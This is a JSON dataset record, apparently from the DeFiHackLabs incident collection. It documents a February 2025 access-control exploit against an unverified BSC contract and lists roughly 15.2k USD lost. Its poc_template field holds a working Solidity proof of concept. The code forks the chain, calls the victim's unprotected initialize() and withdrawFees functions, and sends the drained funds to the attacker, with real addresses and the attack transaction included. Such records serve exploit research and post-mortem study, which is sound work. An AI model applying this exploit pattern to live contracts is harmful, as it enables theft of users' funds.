@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250215_unverified_d4f1",
+  "slug": "unverifiedd4f1_accesscontrol",
+  "vuln_type": "access-control",
+  "protocol_name": "unverified_d4f1",
+  "attack_date": "2025-02-15",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "unverified_d4f1 - access-control - Lost: ~15.2k - Lost: ~15.2k",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 15.2k USD\n// Attacker : 0x8149f77504007450711023cf0ec11bdd6348401f\n// Attack Contract : https://bscscan.com/address/0x009e64c02848dc51aa3f46775c2cfbf1190c2841\n// Vulnerable Contract : https://bscscan.com/address/0xd4f1afd0331255e848c119ca39143d41144f7cb3\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0xc7fc7e066ec2d4ea659061b75308c9016c0efab329d1055c2a8d91cc11dc3868\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xd4f1afd0331255e848c119ca39143d41144f7cb3\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1890776122918309932\n// Twitter Guy : https://x.com/TenArmorAlert/status/1890776122918309932\n// Hacking God : N/A\n\naddress constant addr = 0xD4F1AFD0331255e848c119CA39143D41144f7Cb3;\naddress constant zero = 0x0000000000000000000000000000000000000000;\naddress constant attacker = 0xF30Be320c55038d7F784c561E56340439Dd1a283;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 46681362);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        deal(address(attC), 23.007026290916617 ether);\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n    }\n}\n\n// 0x009E64c02848dc51aA3f46775c2cfBf1190C2841\ncontract AttackerC {\n    constructor() {\n        // call_1: addr.initialize()\n        (bool s1, ) = addr.call(abi.encodeWithSelector(bytes4(keccak256(\"initialize()\"))));\n        require(s1, \"init failed\");\n        // call_2: addr.withdrawFees(address _to, uint256 _amount)\n        (bool s2, ) = addr.call(\n            abi.encodeWithSelector(\n                bytes4(keccak256(\"withdrawFees(address,uint256)\")),\n                zero,\n                uint256(23007026290916620075)\n            )\n        );\n        require(s2, \"withdrawFees failed\");\n        // call_3: send value to tx.origin\n        payable(tx.origin).transfer(23007026290916620075);\n    } \n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-02/unverified_d4f1_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~15.2k"
+  }
+}
